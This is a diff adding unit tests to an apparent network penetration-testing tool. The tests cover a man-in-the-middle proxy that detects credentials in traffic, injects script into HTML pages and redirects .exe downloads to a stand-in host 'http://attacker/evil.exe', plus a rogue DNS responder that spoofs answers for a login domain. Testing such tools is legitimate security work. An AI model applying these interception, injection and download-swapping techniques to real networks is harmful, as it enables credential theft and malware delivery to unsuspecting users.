@@ -153,3 +153,63 @@ def test_scanner_rejects_bad_input():
 def test_scanner_accepts_ip_and_cidr():
     assert scanner._validate_range("10.0.0.1") == "10.0.0.1"
     assert scanner._validate_range("192.168.0.0/24") == "192.168.0.0/24"
+
+
+# ---- cross-platform proxy MITM tools ------------------------------------
+from nethra.tools import proxy  # noqa: E402
+
+
+def test_proxy_credential_detection():
+    assert proxy.find_credentials("user=bob&password=hunter2")
+    assert proxy.find_credentials("nothing sensitive here") is None
+
+
+def test_proxy_html_injection():
+    out = proxy.inject_into_html("<html><body>hi</body></html>", "<script>x</script>")
+    assert out == "<html><body>hi<script>x</script></body></html>"
+    # no </body>: snippet is appended, not lost
+    assert proxy.inject_into_html("<p>hi</p>", "<script>x</script>").endswith("<script>x</script>")
+
+
+def test_proxy_path_extension_match():
+    assert proxy.path_has_extension("/downloads/setup.exe", ".exe")
+    assert proxy.path_has_extension("/file.PDF?v=2", "pdf")  # case + query tolerant
+    assert not proxy.path_has_extension("/index.html", ".exe")
+
+
+def test_injector_addon_rewrites_html_flow():
+    from mitmproxy.test import tflow, tutils
+    f = tflow.tflow(resp=tutils.tresp(content=b"<html><body>hi</body></html>"))
+    f.response.headers["content-type"] = "text/html"
+    proxy.Injector("<script>x</script>").response(f)
+    assert b"<script>x</script></body>" in f.response.content
+
+
+def test_injector_addon_ignores_non_html():
+    from mitmproxy.test import tflow, tutils
+    f = tflow.tflow(resp=tutils.tresp(content=b"binary"))
+    f.response.headers["content-type"] = "application/octet-stream"
+    inj = proxy.Injector("<script>x</script>")
+    inj.response(f)
+    assert f.response.content == b"binary" and inj.hits == 0
+
+
+def test_file_replacer_short_circuits_with_redirect():
+    from mitmproxy.test import tflow
+    f = tflow.tflow()
+    f.request.path = "/dl/installer.exe"
+    proxy.FileReplacer(".exe", "http://attacker/evil.exe").request(f)
+    assert f.response is not None and f.response.status_code == 302
+    assert f.response.headers["Location"] == "http://attacker/evil.exe"
+
+
+# ---- cross-platform rogue DNS -------------------------------------------
+from nethra.tools import dns_spoof  # noqa: E402
+
+
+def test_dns_spoof_answers_target_with_redirect_ip():
+    from dnslib import DNSRecord, QTYPE, A
+    query = DNSRecord.question("login.example.com").pack()
+    reply = DNSRecord.parse(dns_spoof.build_reply(query, "example.com", "10.0.0.5"))
+    answers = [rr for rr in reply.rr if rr.rtype == QTYPE.A]
+    assert answers and str(answers[0].rdata) == "10.0.0.5"
